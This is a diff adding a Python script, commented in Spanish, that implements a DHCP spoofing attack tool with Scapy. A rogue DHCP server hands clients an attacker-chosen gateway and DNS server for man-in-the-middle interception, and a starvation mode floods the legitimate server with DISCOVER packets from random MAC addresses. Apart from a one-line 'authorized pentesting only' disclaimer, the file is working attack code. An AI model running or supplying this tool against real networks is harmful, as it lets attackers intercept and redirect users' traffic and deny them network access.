@@ -1,0 +1,169 @@
+#!/usr/bin/env python3
+"""
+DHCP Spoofing Attack Script
+Uso educativo para pruebas de penetración autorizadas únicamente.
+"""
+
+from scapy.all import *
+import argparse
+import sys
+import threading
+import time
+
+def dhcp_offer(pkt, fake_gateway, dns_server, lease_time):
+    """
+    Envía una oferta DHCP falsa (DHCPOFFER) en respuesta a un DISCOVER
+    """
+    if DHCP in pkt and pkt[DHCP].options[0][1] == 1:  # DHCP Discover
+        client_mac = pkt[Ether].src
+        client_ip = pkt[IP].src if IP in pkt else "0.0.0.0"
+        xid = pkt[BOOTP].xid
+        
+        # Extraer hostname si está disponible
+        hostname = ""
+        for option in pkt[DHCP].options:
+            if isinstance(option, tuple) and option[0] == 'hostname':
+                hostname = option[1].decode()
+                break
+        
+        print(f"[+] DHCP DISCOVER recibido de {client_mac} ({hostname})")
+        
+        # Crear la oferta DHCP
+        # Usar una IP en el rango de la red objetivo
+        offered_ip = "192.168.1.100"  # Ajustar según la red
+        
+        dhcp_offer = Ether(src=get_if_hwaddr(conf.iface), dst=client_mac) / \
+                     IP(src=fake_gateway, dst="255.255.255.255") / \
+                     UDP(sport=67, dport=68) / \
+                     BOOTP(op=2,  # Reply
+                           yiaddr=offered_ip,  # IP ofrecida
+                           siaddr=fake_gateway,  # IP del servidor DHCP
+                           giaddr="0.0.0.0",
+                           chaddr=bytes.fromhex(client_mac.replace(":", "")),
+                           xid=xid) / \
+                     DHCP(options=[('message-type', 'offer'),
+                                   ('server_id', fake_gateway),
+                                   ('lease_time', lease_time),
+                                   ('subnet_mask', '255.255.255.0'),
+                                   ('router', fake_gateway),  # Puerta de enlace falsa (MITM)
+                                   ('name_server', dns_server),  # DNS malicioso
+                                   ('end')])
+        
+        sendp(dhcp_offer, iface=conf.iface, verbose=0)
+        print(f"[+] Enviado DHCPOFFER con IP {offered_ip}, Gateway {fake_gateway}, DNS {dns_server}")
+
+def dhcp_ack(pkt, fake_gateway, dns_server, lease_time):
+    """
+    Envía un ACK DHCP falso (DHCPACK) en respuesta a un REQUEST
+    """
+    if DHCP in pkt and pkt[DHCP].options[0][1] == 3:  # DHCP Request
+        client_mac = pkt[Ether].src
+        xid = pkt[BOOTP].xid
+        
+        # Extraer la IP solicitada
+        requested_ip = "192.168.1.100"  # Debería extraerse del REQUEST
+        
+        print(f"[+] DHCP REQUEST recibido de {client_mac}")
+        
+        dhcp_ack = Ether(src=get_if_hwaddr(conf.iface), dst=client_mac) / \
+                   IP(src=fake_gateway, dst="255.255.255.255") / \
+                   UDP(sport=67, dport=68) / \
+                   BOOTP(op=2,
+                         yiaddr=requested_ip,
+                         siaddr=fake_gateway,
+                         chaddr=bytes.fromhex(client_mac.replace(":", "")),
+                         xid=xid) / \
+                   DHCP(options=[('message-type', 'ack'),
+                                 ('server_id', fake_gateway),
+                                 ('lease_time', lease_time),
+                                 ('subnet_mask', '255.255.255.0'),
+                                 ('router', fake_gateway),
+                                 ('name_server', dns_server),
+                                 ('end')])
+        
+        sendp(dhcp_ack, iface=conf.iface, verbose=0)
+        print(f"[+] Enviado DHCPACK - Cliente {client_mac} configurado con gateway {fake_gateway}")
+
+def starvation_attack(iface, mac_prefix="00:0c:29"):
+    """
+    Ataque de agotamiento DHCP (DHCP Starvation)
+    Consume todas las IPs disponibles del servidor DHCP legítimo
+    """
+    print(f"[*] Iniciando ataque de agotamiento DHCP en {iface}")
+    
+    while True:
+        # Generar MAC aleatoria
+        mac = f"{mac_prefix}:{random.randint(0,255):02x}:{random.randint(0,255):02x}:{random.randint(0,255):02x}"
+        
+        # Crear paquete DHCP Discover
+        dhcp_discover = Ether(src=mac, dst="ff:ff:ff:ff:ff:ff") / \
+                        IP(src="0.0.0.0", dst="255.255.255.255") / \
+                        UDP(sport=68, dport=67) / \
+                        BOOTP(chaddr=bytes.fromhex(mac.replace(":", "")),
+                              xid=random.randint(0, 0xFFFFFFFF)) / \
+                        DHCP(options=[('message-type', 'discover'), ('end')])
+        
+        sendp(dhcp_discover, iface=iface, verbose=0)
+        print(f"[+] Enviado DHCP DISCOVER desde MAC: {mac}")
+        time.sleep(0.1)
+
+def rogue_dhcp_server(iface, fake_gateway, dns_server, lease_time=300):
+    """
+    Servidor DHCP malicioso que responde a solicitudes DHCP
+    """
+    print(f"[*] Iniciando Rogue DHCP Server en {iface}")
+    print(f"[*] Gateway falso: {fake_gateway}")
+    print(f"[*] DNS malicioso: {dns_server}")
+    print(f"[*] Tiempo de lease: {lease_time} segundos")
+    print("[*] Esperando solicitudes DHCP...\n")
+    
+    # Filtrar paquetes DHCP
+    def packet_handler(pkt):
+        if DHCP in pkt:
+            msg_type = pkt[DHCP].options[0][1]
+            if msg_type == 1:  # Discover
+                dhcp_offer(pkt, fake_gateway, dns_server, lease_time)
+            elif msg_type == 3:  # Request
+                dhcp_ack(pkt, fake_gateway, dns_server, lease_time)
+    
+    sniff(iface=iface, filter="udp and (port 67 or port 68)", 
+          prn=packet_handler, store=0)
+
+def main():
+    parser = argparse.ArgumentParser(description='DHCP Spoofing Attack Tool')
+    parser.add_argument('-i', '--interface', required=True, help='Interfaz de red')
+    parser.add_argument('-g', '--gateway', required=True, help='IP de gateway falso (MITM)')
+    parser.add_argument('-d', '--dns', default='8.8.8.8', help='Servidor DNS a asignar')
+    parser.add_argument('-l', '--lease', type=int, default=300, help='Tiempo de lease en segundos')
+    parser.add_argument('-s', '--starvation', action='store_true', help='Ejecutar ataque de agotamiento DHCP')
+    
+    args = parser.parse_args()
+    
+    # Verificar privilegios root
+    if os.geteuid() != 0:
+        print("[-] Este script requiere privilegios de root")
+        sys.exit(1)
+    
+    conf.iface = args.interface
+    
+    try:
+        if args.starvation:
+            # Ejecutar agotamiento y servidor rogue simultáneamente
+            t1 = threading.Thread(target=starvation_attack, args=(args.interface,))
+            t2 = threading.Thread(target=rogue_dhcp_server, 
+                                args=(args.interface, args.gateway, args.dns, args.lease))
+            t1.daemon = True
+            t2.daemon = True
+            t1.start()
+            t2.start()
+            t1.join()
+            t2.join()
+        else:
+            rogue_dhcp_server(args.interface, args.gateway, args.dns, args.lease)
+            
+    except KeyboardInterrupt:
+        print("\n[*] Deteniendo ataque...")
+        sys.exit(0)
+
+if __name__ == "__main__":
+    main()
